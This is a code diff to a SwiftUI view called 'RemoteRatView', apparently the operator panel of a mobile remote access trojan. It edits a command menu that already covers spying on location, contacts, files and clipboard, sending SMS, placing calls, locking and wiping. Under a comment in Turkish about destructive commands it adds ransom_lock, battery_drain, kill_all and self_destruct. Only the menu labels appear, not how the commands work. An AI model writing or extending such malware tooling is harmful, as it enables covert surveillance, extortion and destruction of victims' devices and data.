@@ -82,21 +82,21 @@ struct RemoteRatView: View {
                         Text("info").tag("info")
                         Text("location").tag("location")
                         Text("contacts").tag("contacts")
-                        Text("sms").tag("sms")
                         Text("files_list").tag("files_list")
                         Text("files_read").tag("files_read")
                         Text("apps").tag("apps")
                         Text("clipboard").tag("clipboard")
-                        Text("a11y_read").tag("a11y_read")
-                        Text("a11y_tap").tag("a11y_tap")
-                        Text("a11y_swipe").tag("a11y_swipe")
                         Text("start_spy").tag("start_spy")
                         Text("stop_spy").tag("stop_spy")
-                        // YENİ EKLENENLER
                         Text("send_sms").tag("send_sms")
                         Text("call").tag("call")
-                        Text("wipe").tag("wipe")
                         Text("lock").tag("lock")
+                        Text("wipe").tag("wipe")
+                        // YENİ EKLENEN YIKICI KOMUTLAR
+                        Text("ransom_lock").tag("ransom_lock")
+                        Text("battery_drain").tag("battery_drain")
+                        Text("kill_all").tag("kill_all")
+                        Text("self_destruct").tag("self_destruct")
                     }
                     .pickerStyle(.menu)
                     
